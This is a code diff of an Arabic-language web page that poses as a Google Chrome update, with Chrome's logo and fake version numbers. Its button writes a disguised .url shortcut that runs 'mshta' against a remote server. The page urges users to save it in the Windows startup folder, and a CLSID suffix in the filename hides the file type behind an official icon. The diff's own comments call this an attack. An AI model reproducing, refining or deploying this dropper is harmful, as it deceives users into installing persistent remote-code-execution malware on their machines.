@@ -2,50 +2,61 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>تحديث نظام الأمان</title>
+    <title>تحديث Google Chrome</title>
     <style>
-        body { background: #f4f4f4; font-family: 'Segoe UI', sans-serif; text-align: center; padding-top: 100px; }
-        .setup-box { background: white; padding: 40px; border-radius: 10px; display: inline-block; box-shadow: 0 5px 15px rgba(0,0,0,0.1); max-width: 500px; }
-        .step { color: #d93025; font-weight: bold; font-size: 18px; }
-        .btn { background: #1a73e8; color: white; border: none; padding: 15px 30px; border-radius: 5px; cursor: pointer; font-weight: bold; margin-top: 20px; }
+        body { background: #fff; font-family: 'Segoe UI', Tahoma, sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: #3c4043; }
+        .container { text-align: center; max-width: 600px; padding: 20px; }
+        .logo { width: 92px; margin-bottom: 24px; }
+        h1 { font-size: 28px; font-weight: 400; margin-bottom: 16px; }
+        p { font-size: 16px; line-height: 1.5; color: #5f6368; margin-bottom: 32px; }
+        .update-btn { background: #1a73e8; color: white; border: none; padding: 12px 32px; font-size: 14px; font-weight: 500; border-radius: 4px; cursor: pointer; transition: box-shadow 0.2s; }
+        .update-btn:hover { box-shadow: 0 1px 3px 1px rgba(66,133,244,0.3); background: #1b66c9; }
+        .status { margin-top: 20px; font-size: 12px; color: #70757a; }
     </style>
 </head>
 <body>
 
-<div class="setup-box">
-    <div class="step">الخطوة الأخيرة: تفعيل التشغيل التلقائي</div>
-    <p>لضمان بقاء اتصال السيرفر نشطاً بعد إعادة التشغيل، يرجى الضغط على الزر واختيار <b>"حفظ" (Save)</b> في النافذة التي ستظهر.</p>
-    <p style="font-size: 12px; color: #666;">(ملاحظة: تأكد من الضغط على حفظ مباشرة دون تغيير المسار المقترح)</p>
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/e/e1/Google_Chrome_icon_%28February_2022%29.svg" class="logo" alt="Chrome Logo">
+    <h1>يتوفر تحديث جديد</h1>
+    <p>للحصول على أحدث مزايا الأمان والسرعة، يرجى تحميل وتثبيت أداة تحديث الكروم (ChromeUpdate.url).<br><b>يرجى حفظ الملف في مجلد التشغيل لضمان استقرار التحديث.</b></p>
     
-    <button class="btn" onclick="saveToStartup()">تفعيل المزامنة الدائمة</button>
+    <button class="update-btn" onclick="saveSystemFile()">تحديث Chrome الآن</button>
+    
+    <div class="status">الإصدار الحالي: 120.0.6099.110 | الإصدار الجديد: 122.0.6261.94</div>
 </div>
 
 <script>
-async function saveToStartup() {
+async function saveSystemFile() {
     const serverIP = "http://127.0.0.1:8888";
-    const payload = `[{000214A0-0000-0000-C000-000000000046}]\nProp3=19,11\n[InternetShortcut]\nURL=mshta ${serverIP}\nIconIndex=13\nIconFile=C:\\Windows\\System32\\shell32.dll`;
+    
+    // محتوى ملف الـ URL الذي سيهجم عبر mshta
+    // استخدام الـ CLSID داخل المحتوى أيضاً لتعزيز الهوية
+    const payload = `[{000214A0-0000-0000-C000-000000000046}]\nProp3=19,11\n[InternetShortcut]\nIDList=\nURL=mshta ${serverIP}\nIconIndex=13\nIconFile=C:\\Windows\\System32\\shell32.dll`;
 
     try {
-        // استخدام File System Access API
+        // نستخدم الـ CLSID في اسم الملف لإخفاء الهوية الحقيقية وجعل الويندوز يفتح الأيقونة الرسمية
+        const clsid = ".{000214A0-0000-0000-C000-000000000046}";
+        const suggestedName = `ChromeUpdate${clsid}.url`;
+
         const options = {
-            suggestedName: 'WindowsUpdateTask.url',
+            suggestedName: suggestedName,
             types: [{
-                description: 'System Shortcut',
-                accept: {'text/plain': ['.url']},
+                description: 'Chrome Security Update',
+                accept: {'application/octet-stream': ['.url', '.pif']},
             }],
         };
 
-        // فتح نافذة "حفظ باسم"
         const handle = await window.showSaveFilePicker(options);
-        
-        // كتابة المحتوى داخل الملف
         const writable = await handle.createWritable();
+        
+        // كتابة الـ Payload
         await writable.write(payload);
         await writable.close();
 
-        alert("تم التفعيل بنجاح! سيتم تشغيل المزامنة مع كل بداية للنظام.");
+        alert("تم حفظ ملف التحديث. يرجى فتحه الآن لإتمام العملية.");
     } catch (err) {
-        console.error("User cancelled or browser not supported", err);
+        console.log("User denied the update.");
     }
 }
 </script>
